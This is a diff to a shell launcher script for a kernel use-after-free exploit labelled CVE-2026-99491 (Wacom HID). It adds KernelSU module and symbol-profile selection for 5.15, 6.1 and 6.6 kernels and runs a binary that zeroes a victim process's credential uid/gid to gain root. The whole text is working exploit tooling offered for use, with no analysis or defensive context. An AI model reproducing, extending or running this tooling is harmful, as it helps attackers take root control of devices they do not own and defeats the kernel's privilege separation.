@@ -6,6 +6,11 @@ D=$(cd "$(dirname "$0")" && pwd)
 cd "$D"
 export TMPDIR="$D"
 
+# Generated files must stay readable for the cred-changed child.
+umask 022
+# Zero the victim cred uid/gid fields; the cap-only path has no CAP_SETUID.
+export CAPONLY=0
+
 log() { echo "$*"; }
 
 log "[*] CVE-2026-99491 (Wacom HID UAF)"
@@ -116,7 +121,10 @@ pick_syms() {
 
 PROFILE=$(pick_profile "$REL" || true)
 if [ -n "$PROFILE" ]; then
-  export CVE99491_PROFILE="$PROFILE"
+  # Pass the release string, not the file path: the child/parker processes run
+  # after the cred change and may no longer be able to read the profile file.
+  PROF_REL_EARLY=$(grep '^release=' "$PROFILE" 2>/dev/null | head -n1 | cut -d= -f2- | tr -d '\r')
+  export CVE99491_PROFILE="${PROF_REL_EARLY:-$PROFILE}"
   log "[*] profile file=$PROFILE"
 else
   log "[!] no 99491 profile matched ($REL); binary will use built-in/default profile"
@@ -145,6 +153,8 @@ fi
 MODULE="$D/99491_ksu_module.bin"
 case "$PROF_REL" in
   6.1.*) [ -f "$D/99491_ksu_module_6.1.bin" ] && MODULE="$D/99491_ksu_module_6.1.bin" ;;
+  6.6.*) [ -f "$D/99491_ksu_module_6.6.bin" ] && MODULE="$D/99491_ksu_module_6.6.bin" ;;
+  5.15.*) [ -f "$D/99491_ksu_module_5.15.bin" ] && MODULE="$D/99491_ksu_module_5.15.bin" ;;
 esac
 if [ -f "$MODULE" ]; then
   export CVE99491_MODULE="$MODULE"
@@ -157,6 +167,13 @@ fi
 if [ -n "${CVE98260_RELEASE:-}" ]; then
   export CVE99491_RELEASE="$CVE98260_RELEASE"
 fi
+
+# Keep the canonical names in sync: some payload binaries read these
+# directly, and the work dir is shared with other builds.
+cp -f "$SYMS" "$D/ko-syms.txt" 2>/dev/null || true
+cp -f "$MODULE" "$D/ksu_module.bin" 2>/dev/null || true
+export CVE99491_SYMS="$D/ko-syms.txt"
+export CVE99491_MODULE="$D/ksu_module.bin"
 
 chmod 755 "$D/s26u_99491" 2>/dev/null || true
 "$D/s26u_99491" 2>&1
